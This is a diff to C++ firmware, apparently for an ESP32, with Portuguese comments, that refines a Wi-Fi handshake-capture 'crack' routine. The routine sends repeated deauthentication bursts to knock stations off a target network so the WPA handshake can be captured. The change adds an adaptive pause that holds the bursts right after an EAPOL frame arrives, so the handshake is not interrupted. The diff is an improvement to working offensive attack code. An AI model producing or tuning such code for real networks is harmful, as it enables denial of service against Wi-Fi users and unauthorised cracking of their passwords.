@@ -65,6 +65,7 @@ static uint8_t estacoes[CRACK_DEAUTH_ESTACOES][6];
 static std::atomic<int> nEstacoes{0};
 static uint32_t ultimoDeauth = 0;
 static std::atomic<uint32_t> deauthEnviados{0};
+static std::atomic<uint32_t> ultimoEapol{0};  // quando chegou o último EAPOL (p/ pausar o deauth e não cortar o handshake)
 
 bool crackOcupado() { return fase.load(std::memory_order_acquire) != Fase::OCIOSO; }
 bool crackCapturando() { return fase.load(std::memory_order_acquire) == Fase::CAPTURANDO; }
@@ -194,6 +195,7 @@ static void aoReceber(void *buf, wifi_promiscuous_pkt_type_t tipo) {
   static const uint8_t snap[] = {0xAA, 0xAA, 0x03, 0x00, 0x00, 0x00, 0x88, 0x8E};
   if (len < hdr + 8 || memcmp(p + hdr, snap, 8) != 0) return;
   eapols.fetch_add(1, std::memory_order_relaxed);
+  ultimoEapol.store(millis(), std::memory_order_relaxed);  // handshake em andamento: a rajada de deauth segura um pouco
 
   const uint8_t *eapol = p + hdr + 8;             // version(1) type(1) length(2)
   if (len < (int)(eapol - p) + 4 || eapol[1] != 3) return;  // type 3 = EAPOL-Key
@@ -475,6 +477,7 @@ bool chamarCrack(const char *fn, Args a, JsonVariant valor, String &erro) {
     portEXIT_CRITICAL(&crackMux);
     ultimoDeauth = 0;
     deauthEnviados.store(0, std::memory_order_relaxed);
+    ultimoEapol.store(0, std::memory_order_relaxed);
     temResultado = false;
     pacotes.store(0, std::memory_order_relaxed);
     doAlvo.store(0, std::memory_order_relaxed);
@@ -538,9 +541,13 @@ void cuidarCrack() {
       if (pEm && millis() - pEm > 4000) return resultado();
     }
     // Dispara deauth de tempos em tempos para as estações do alvo caírem e reconectarem (o handshake passa no monitor).
+    // Mas se acabou de chegar EAPOL, um handshake está em curso: segura a rajada p/ não cortar o M2 (deauth adaptativo).
     if (usarDeauth && millis() - ultimoDeauth >= CRACK_DEAUTH_INTERVALO_MS) {
-      ultimoDeauth = millis();
-      mandarDeauthRajada();
+      uint32_t ue = ultimoEapol.load(std::memory_order_relaxed);
+      if (ue == 0 || millis() - ue >= CRACK_DEAUTH_PAUSA_MS) {
+        ultimoDeauth = millis();
+        mandarDeauthRajada();
+      }
     }
     if ((millis() - capturaDesde) / 1000 >= CRACK_CAPTURA_MAX_S) return resultado();
     if (millis() - ultimoProgresso > 1000) { ultimoProgresso = millis(); progresso(); }
